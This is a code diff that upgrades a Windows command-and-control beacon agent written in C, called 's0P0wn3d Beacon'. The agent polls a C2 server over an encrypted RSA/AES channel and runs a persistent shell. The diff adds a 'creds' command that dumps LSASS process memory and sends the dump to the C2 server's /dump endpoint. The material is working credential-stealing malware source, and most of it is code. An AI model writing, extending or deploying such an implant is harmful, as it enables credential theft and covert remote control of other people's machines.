@@ -1,20 +1,13 @@
 /*
- * agent/main.c — s0P0wn3d Beacon (M2)
+ * agent/main.c — s0P0wn3d Beacon (M3)
  *
  * Windows agent with:
  *   - RSA-2048 key exchange (one-time handshake)
  *   - AES-256-CBC encrypted communication
  *   - Persistent shell session
+ *   - LSASS memory dump (credential extraction)
  *
- * Handshake flow:
- *   1. GET /key → receive RSA public key (base64 PEM)
- *   2. Generate 32-byte random session key
- *   3. Encrypt session key with RSA public key (OAEP)
- *   4. POST /handshake with base64(RSA_ciphertext)
- *   5. All subsequent traffic is AES-256-CBC encrypted
- *
- * Build: x86_64-w64-mingw32-gcc (MinGW-w64) + OpenSSL
- * ATT&CK: T1059.003, T1071.001, T1573
+ * ATT&CK: T1059.003, T1071.001, T1573, T1003.001
  */
 
 #define _WIN32_WINNT 0x0601
@@ -30,6 +23,7 @@
 #include "../shared/crypto.h"
 #include "../shared/cJSON.h"
 #include "shell.h"
+#include "memdump.h"
 
 #pragma comment(lib, "ws2_32.lib")
 #pragma comment(lib, "ole32.lib")
@@ -83,30 +77,20 @@ static void get_system_info(char *out, size_t out_size)
 
 /* ── Crypto helpers ────────────────────────────────────────────────── */
 
-/*
- * Encrypt a JSON string for transmission.
- * Output: base64(IV + AES_ciphertext)
- */
-static int encrypt_for_send(const char *plaintext,
+static int encrypt_for_send(const unsigned char *plaintext, size_t plaintext_len,
                             char *out_b64, size_t out_b64_size)
 {
     unsigned char encrypted[MAX_ENCRYPTED_LEN];
     size_t enc_len = 0;
 
     if (crypto_aes_encrypt(g_state.session_key,
-                           (const unsigned char *)plaintext,
-                           strlen(plaintext),
+                           plaintext, plaintext_len,
                            encrypted, &enc_len) != 0)
         return -1;
 
     return crypto_base64_encode(encrypted, enc_len, out_b64, out_b64_size);
 }
 
-/*
- * Decrypt a received base64 string.
- * Input: base64(IV + AES_ciphertext)
- * Output: plaintext JSON
- */
 static int decrypt_received(const char *b64_input,
                             char *out_plaintext, size_t out_plaintext_size)
 {
@@ -139,7 +123,6 @@ static int perform_handshake(void)
 {
     char resp_buf[4096];
     char pub_pem[2048];
-    char b64_pub[3072];
     unsigned char rsa_ciphertext[256];
     size_t rsa_ciphertext_len = 0;
     char b64_ciphertext[512];
@@ -147,14 +130,12 @@ static int perform_handshake(void)
 
     printf("[agent] performing handshake...\n");
 
-    /* Step 1: GET /key → receive RSA public key (base64 PEM) */
     long len = http_get(C2_HOST, C2_PORT, EP_KEY, resp_buf, sizeof(resp_buf));
     if (len <= 0) {
         fprintf(stderr, "[agent] handshake: failed to GET /key\n");
         return -1;
     }
 
-    /* Decode base64 to get PEM */
     if (crypto_base64_decode(resp_buf, strlen(resp_buf),
                              (unsigned char *)pub_pem,
                              (size_t *)&len) != 0) {
@@ -163,13 +144,11 @@ static int perform_handshake(void)
     }
     pub_pem[len] = '\0';
 
-    /* Step 2: Generate 32-byte random session key */
     if (crypto_random(g_state.session_key, AES_KEY_SIZE) != 0) {
         fprintf(stderr, "[agent] handshake: failed to generate session key\n");
         return -1;
     }
 
-    /* Step 3: Encrypt session key with RSA public key (OAEP) */
     if (crypto_rsa_encrypt(pub_pem,
                            g_state.session_key, AES_KEY_SIZE,
                            rsa_ciphertext, &rsa_ciphertext_len) != 0) {
@@ -177,7 +156,6 @@ static int perform_handshake(void)
         return -1;
     }
 
-    /* Step 4: POST /handshake with base64(RSA_ciphertext) */
     if (crypto_base64_encode(rsa_ciphertext, rsa_ciphertext_len,
                              b64_ciphertext, sizeof(b64_ciphertext)) != 0) {
         fprintf(stderr, "[agent] handshake: base64 encode failed\n");
@@ -194,6 +172,64 @@ static int perform_handshake(void)
     g_state.handshake_done = 1;
     printf("[agent] handshake complete — AES-256-CBC session established\n");
     return 0;
+}
+
+/* ── Creds command handler ─────────────────────────────────────────── */
+
+/*
+ * Execute the "creds" command:
+ *   1. Dump LSASS memory
+ *   2. POST the raw binary to /dump (encrypted)
+ *   3. Return a summary string
+ */
+static void handle_creds(char *output, size_t output_size)
+{
+    /* Allocate dump buffer (10 MB) */
+    unsigned char *dump_buf = (unsigned char *)malloc(DUMP_MAX_SIZE);
+    if (!dump_buf) {
+        strncpy(output, "creds: malloc failed", output_size - 1);
+        return;
+    }
+
+    size_t dump_size = 0;
+
+    /* Dump LSASS */
+    if (memdump_process("lsass.exe", dump_buf, &dump_size, DUMP_MAX_SIZE) != 0) {
+        free(dump_buf);
+        strncpy(output, "creds: lsass dump failed (access denied or not found)",
+                output_size - 1);
+        return;
+    }
+
+    if (dump_size == 0) {
+        free(dump_buf);
+        strncpy(output, "creds: lsass dump empty", output_size - 1);
+        return;
+    }
+
+    /* Encrypt and POST to /dump */
+    char encrypted_b64[MAX_ENCRYPTED_LEN];
+    if (encrypt_for_send(dump_buf, dump_size, encrypted_b64, sizeof(encrypted_b64)) != 0) {
+        free(dump_buf);
+        strncpy(output, "creds: encrypt failed", output_size - 1);
+        return;
+    }
+
+    char post_resp[256];
+    long resp_len = http_post(C2_HOST, C2_PORT, EP_DUMP,
+                              encrypted_b64, post_resp, sizeof(post_resp));
+
+    free(dump_buf);
+
+    if (resp_len > 0) {
+        snprintf(output, output_size,
+                 "creds: lsass dump sent (%zu bytes, encrypted)\n",
+                 dump_size);
+    } else {
+        snprintf(output, output_size,
+                 "creds: lsass dump generated (%zu bytes) but POST /dump failed\n",
+                 dump_size);
+    }
 }
 
 /* ── Command dispatcher ────────────────────────────────────────────── */
@@ -238,6 +274,9 @@ static void dispatch_command(const command_t *cmd,
     } else if (strcmp(cmd->cmd, CMD_INFO) == 0) {
         get_system_info(output, output_size);
 
+    } else if (strcmp(cmd->cmd, CMD_CREDS) == 0) {
+        handle_creds(output, output_size);
+
     } else {
         snprintf(output, output_size, "unknown_cmd: %s\n", cmd->cmd);
     }
@@ -253,7 +292,6 @@ static void beacon_loop(void)
     char resp_buf[MAX_OUTPUT_LEN];
     char plaintext_buf[MAX_OUTPUT_LEN];
     char output_buf[MAX_OUTPUT_LEN];
-    char encrypted_buf[MAX_ENCRYPTED_LEN];
     char post_body[MAX_ENCRYPTED_LEN];
     char post_resp[256];
 
@@ -262,7 +300,6 @@ static void beacon_loop(void)
     for (;;) {
         poll_count++;
 
-        /* If handshake not done, perform it */
         if (!g_state.handshake_done) {
             if (perform_handshake() != 0) {
                 Sleep(POLL_INTERVAL * 1000);
@@ -270,7 +307,7 @@ static void beacon_loop(void)
             }
         }
 
-        /* 1. Poll controller (GET /ping) */
+        /* 1. Poll controller */
         long len = http_get(C2_HOST, C2_PORT, EP_PING, resp_buf, sizeof(resp_buf));
         if (len <= 0) {
             fprintf(stderr, "[agent] poll #%d: no response\n", poll_count);
@@ -288,12 +325,11 @@ static void beacon_loop(void)
         /* 3. Parse JSON */
         cJSON *root = cJSON_Parse(plaintext_buf);
         if (!root) {
-            fprintf(stderr, "[agent] poll #%d: invalid JSON after decrypt\n", poll_count);
+            fprintf(stderr, "[agent] poll #%d: invalid JSON\n", poll_count);
             Sleep(POLL_INTERVAL * 1000);
             continue;
         }
 
-        /* Extract fields */
         command_t cmd;
         cmd.cmd  = CMD_NONE;
         cmd.args = "";
@@ -310,7 +346,7 @@ static void beacon_loop(void)
         if (cJSON_IsNumber(seq_json))
             cmd.seq = (int)seq_json->valuedouble;
 
-        /* 4. Heartbeat (no command) */
+        /* 4. Heartbeat */
         if (cmd.cmd == CMD_NONE || strcmp(cmd.cmd, CMD_NONE) == 0) {
             cJSON_Delete(root);
             Sleep(POLL_INTERVAL * 1000);
@@ -333,7 +369,8 @@ static void beacon_loop(void)
         char *result_str = cJSON_PrintUnformatted(result);
 
         /* 7. Encrypt and POST */
-        if (encrypt_for_send(result_str, post_body, sizeof(post_body)) != 0) {
+        if (encrypt_for_send((const unsigned char *)result_str, strlen(result_str),
+                             post_body, sizeof(post_body)) != 0) {
             fprintf(stderr, "[agent] poll #%d: encrypt failed\n", poll_count);
             free(result_str);
             cJSON_Delete(result);
@@ -343,7 +380,7 @@ static void beacon_loop(void)
         }
 
         http_post(C2_HOST, C2_PORT, EP_RESULT, post_body, post_resp, sizeof(post_resp));
-        printf("[agent] poll #%d: encrypted result sent (%zu bytes plaintext)\n",
+        printf("[agent] poll #%d: result sent (%zu bytes)\n",
                poll_count, strlen(output_buf));
 
         free(result_str);
@@ -369,19 +406,19 @@ int main(void)
 
     CoInitializeEx(NULL, COINIT_APARTMENTTHREADED);
 
-    /* Initialize state */
     memset(&g_state, 0, sizeof(g_state));
     generate_session_id(g_state.session_id, sizeof(g_state.session_id));
     g_state.handshake_done = 0;
     g_state.seq = 0;
 
     printf("[agent] ═══════════════════════════════════════════\n");
-    printf("[agent]  s0P0wn3d Beacon — M2 (Encrypted Channel)\n");
+    printf("[agent]  s0P0wn3d Beacon — M3 (Credential Access)\n");
     printf("[agent] ═══════════════════════════════════════════\n");
     printf("[agent] session: %s\n", g_state.session_id);
     printf("[agent] target:  %s:%d\n", C2_HOST, C2_PORT);
     printf("[agent] poll:    %ds\n", POLL_INTERVAL);
     printf("[agent] crypto:  RSA-2048-OAEP + AES-256-CBC\n");
+    printf("[agent] creds:   LSASS memory dump (Win32 API)\n");
     printf("[agent] ═══════════════════════════════════════════\n");
 
     beacon_loop();
